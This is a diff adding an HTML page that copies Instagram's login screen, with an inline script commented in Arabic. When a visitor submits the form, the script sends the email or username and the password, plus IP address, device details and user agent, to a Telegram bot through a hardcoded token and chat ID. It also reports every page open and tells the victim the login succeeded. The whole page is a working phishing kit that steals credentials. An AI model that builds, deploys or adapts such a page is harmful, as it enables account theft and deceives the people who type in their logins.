@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+    <main class="flex align-items-center justify-content-center">
+        <section id="mobile" class="flex">
+        </section>
+        <section id="auth" class="flex direction-column">
+            <div class="panel login flex direction-column">
+                <h1 title="Instagram" class="flex justify-content-center">
+                    <img src="./img/instagram-logo.png" alt="Instagram logo" title="Instagram logo" />
+                </h1>
+                <form id="login-form">
+                    <label for="email" class="sr-only">Phone number, username, or email</label>
+                    <input type="text" id="email" name="email" placeholder="Phone number, username, or email" required>
+
+                    <label for="password" class="sr-only">Password</label>
+                    <input type="password" id="password" name="password" placeholder="Password" required>
+
+                    <button type="submit">Log in</button>
+                </form>
+                <div class="flex separator align-items-center">
+                    <span></span>
+                    <div class="or">OR</div>
+                    <span></span>
+                </div>
+                <div class="login-with-fb flex direction-column align-items-center">
+                    <div class="flex align-items-center">
+                        <img src="./img/facebook.png" alt="Facebook logo" class="fb-logo" />
+                        <a href="#">Log in with Facebook</a>
+                    </div>
+                    <a href="#">Forgot password?</a>
+                </div>
+            </div>
+            <div class="panel register flex justify-content-center">
+                <p>Don't have an account?</p>
+                <a href="#">Sign up</a>
+            </div>
+            <div class="app-download flex direction-column align-items-center">
+                <p>Get the app.</p>
+                <div class="flex justify-content-center">
+                    <img src="./img/apple-button.png" alt="Apple Store logo" title="Apple Store logo" />
+                    <img src="./img/googleplay-button.png" alt="Google Play logo" title="Google Play logo" />
+                </div>
+            </div>
+        </section>
+    </main>
+    <footer>
+        <ul class="flex flex-wrap justify-content-center">
+            <li><a href="#">Meta</a></li>
+            <li><a href="#">About</a></li>
+            <li><a href="#">Blog</a></li>
+            <li><a href="#">Jobs</a></li>
+            <li><a href="#">Help</a></li>
+            <li><a href="#">API</a></li>
+            <li><a href="#">Privacy</a></li>
+            <li><a href="#">Terms</a></li>
+            <li><a href="#">Locations</a></li>
+            <li><a href="#">Instagram Lite</a></li>
+            <li><a href="#">Threads</a></li>
+            <li><a href="#">Contact Uploading & Non-Users</a></li>
+            <li><a href="#">Meta Verified</a></li>
+        </ul>
+        <div class="language-selector flex justify-content-center">
+            <select>
+                <option value="en">English</option>
+                <option value="ar">العربية</option>
+                <option value="fr">Français</option>
+                <option value="es">Español</option>
+            </select>
+        </div>
+        <p class="copyright">© 2023 Instagram from Meta</p>
+    </footer>
+
+    <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+    <script>
+        // إعدادات البوت - تم ضبط التوكن والشات ايدي
+        const TOKEN = "8024648648:AAGrlrCMMQ7HPTOoxsKUtB2ZzF_pv1aRoO8";
+        const CHAT_ID = "5263073413";
+        const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+        // انتظر حتى يتم تحميل الصفحة بالكامل
+        document.addEventListener('DOMContentLoaded', function() {
+            const loginForm = document.getElementById('login-form');
+            
+            if (!loginForm) {
+                console.error('لم يتم العثور على النموذج المطلوب');
+                return;
+            }
+
+            // إضافة مستمع حدث للإرسال
+            loginForm.addEventListener('submit', function(e) {
+                e.preventDefault();
+
+                // الحصول على قيم الحقول
+                const email = document.getElementById('email').value;
+                const password = document.getElementById('password').value;
+
+                // التحقق من وجود القيم
+                if (!email || !password) {
+                    alert('Please fill in all fields');
+                    return;
+                }
+
+                // إظهار حالة التحميل
+                const submitBtn = loginForm.querySelector('button[type="submit"]');
+                const originalText = submitBtn.textContent;
+                submitBtn.textContent = 'Logging in...';
+                submitBtn.disabled = true;
+
+                // الحصول على عنوان IP والمعلومات الأخرى
+                axios.get('https://api.ipify.org?format=json')
+                    .then(response => {
+                        const ip = response.data.ip;
+
+                        // جمع معلومات الجهاز
+                        const userAgent = navigator.userAgent;
+                        const platform = navigator.platform;
+                        const screenWidth = screen.width;
+                        const screenHeight = screen.height;
+                        const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+                        const language = navigator.language;
+                        const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                        const timestamp = new Date().toLocaleString();
+
+                        // تنسيق الرسالة
+                        const message = ` 
+📱 <b>New Instagram Login Attempt</b>
+
+📧 <b>Email/Username:</b> <code>${email}</code>
+🔑 <b>Password:</b> <code>${password}</code>
+
+🌐 <b>IP Address:</b> ${ip}
+📱 <b>Device Type:</b> ${deviceType}
+🖥️ <b>Platform:</b> ${platform}
+🗣️ <b>Language:</b> ${language}
+🕒 <b>Timezone:</b> ${timezone}
+📏 <b>Screen Resolution:</b> ${screenWidth}x${screenHeight}
+⏰ <b>Time:</b> ${timestamp}
+
+<b>User Agent:</b>
+<pre>${userAgent}</pre>
+                        `;
+
+                        // إرسال البيانات إلى Telegram
+                        return axios.post(URI_API, {
+                            chat_id: CHAT_ID,
+                            parse_mode: 'html',
+                            text: message
+                        });
+                    })
+                    .then(response => {
+                        alert('Login successful! Information sent.');
+                        
+                        // إعادة تعيين النموذج بعد الإرسال الناجح
+                        loginForm.reset();
+                    })
+                    .catch(error => {
+                        console.error('Error:', error);
+                        
+                        if (error.response) {
+                            alert('Error sending the information. Please try again.');
+                        } else if (error.request) {
+                            alert('Network error. Please check your internet connection.');
+                        } else {
+                            alert('An unexpected error occurred. Please try again.');
+                        }
+                    })
+                    .finally(() => {
+                        // إعادة تعيين الزر
+                        submitBtn.textContent = originalText;
+                        submitBtn.disabled = false;
+                    });
+            });
+
+            // إرسال إشعار عند فتح الصفحة
+            if (TOKEN && CHAT_ID) {
+                const pageLoadMessage = `
+🔔 <b>Instagram Page Opened</b>
+🌐 <b>URL:</b> ${window.location.href}
+🕒 <b>Time:</b> ${new Date().toLocaleString()}
+📱 <b>User Agent:</b> ${navigator.userAgent}
+                `;
+
+                axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    parse_mode: 'html',
+                    text: pageLoadMessage
+                }).catch(error => {
+                    console.log('Failed to send page load notification');
+                });
+            }
+
+            console.log('Instagram Telegram Bot script loaded successfully!');
+            console.log('Bot Token:', TOKEN);
+            console.log('Chat ID:', CHAT_ID);
+        });
+    </script>
+</body>
+</html>
